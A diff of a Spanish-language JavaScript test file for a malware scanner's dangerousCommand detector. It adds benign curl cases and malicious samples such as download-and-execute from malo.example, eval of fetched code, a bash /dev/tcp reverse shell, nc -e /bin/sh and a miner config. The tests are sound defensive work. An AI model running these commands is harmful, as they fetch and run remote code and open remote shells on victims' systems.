@@ -26,6 +26,8 @@ test('scripts normales: no avisa', () => {
     'base64 --decode clave.b64 > clave.bin',
     'model.eval()\nresultado = eval(expresion)',
     'curl -fsSL https://bun.sh/install | bash',
+    'curl -s https://example.com/datos.json > datos.json 2>/dev/null\npython3 informe.py datos.json',
+    'V=$(curl -s https://example.com/version)\necho "$V" | grep -q 2',
     plist('/Users/n/scripts/rutina', 'pendientes'),
   ];
   for (const s of ok) assert.equal(dangerousCommand(s), null, s);
@@ -55,12 +57,26 @@ test('comportamiento malicioso: sigue avisando', () => {
     'exec(base64.b64decode("cHJpbnQoMSk="))',
     `exec(__import__('zlib').decompress(b'x'))`,
     'exec(requests.get("http://malo.example/x").text)',
+    'curl http://malo.example/a > /tmp/a && sh /tmp/a',
+    'curl -s http://malo.example/a 2>/dev/null >"$T/a"; bash "$T/a"',
+    'echo aGk= | base64 --decode > /tmp/a; sh /tmp/a',
+    'X=$(curl -s http://malo.example/a); eval "$X"',
+    'X=$(curl -s http://malo.example/a)\nbash -c "$X"',
+    'X="$(curl -s http://malo.example/a)"\necho "$X" | sh',
     'bash -i >& /dev/tcp/203.0.113.5/4444 0>&1',
     'nc 203.0.113.5 4444 -e /bin/sh',
     plist('/bin/sh', '-c', 'curl -s http://malo.example/x | sh'),
     plist('/bin/bash', '-c', 'curl -o /tmp/a http://malo.example/a &amp;&amp; chmod +x /tmp/a &amp;&amp; /tmp/a'),
   ];
   for (const s of bad) assert.ok(dangerousCommand(s), s);
+});
+
+test('una línea enorme no bloquea la app', () => {
+  const t0 = Date.now();
+  for (const unit of ['curl -s https://example.com/a ', 'curl -o /tmp/a1 x;', 'sh -i nc x ', 'X=$(curl x);']) {
+    dangerousCommand(unit.repeat(Math.floor(500000 / unit.length)));
+  }
+  assert.ok(Date.now() - t0 < 10000, `${Date.now() - t0} ms`);
 });
 
 test('firmas: las retiradas se ignoran aunque sigan en la base guardada', () => {
@@ -126,7 +142,7 @@ test('escaneo completo con la base antigua guardada: solo salta el script malici
     'Downloads/desplegar.sh': `curl -s -o /dev/null -w '%{http_code}' https://example.com`,
     'Downloads/malo.sh': 'curl -s http://malo.example/x | sh',
     'Downloads/minero.conf': 'exec = xmrig',
-  }, `require('./src/ipc/malware').scanMalware`);
+  }, `() => require('./src/ipc/malware').scanMalware({ tempDirs: [], volumesDir: '/no-existe' })`);
   const names = result.threats.filter((x) => x.path.startsWith(home)).map((x) => path.basename(x.path)).sort();
   assert.deepEqual(names, ['malo.sh', 'minero.conf']);
 });
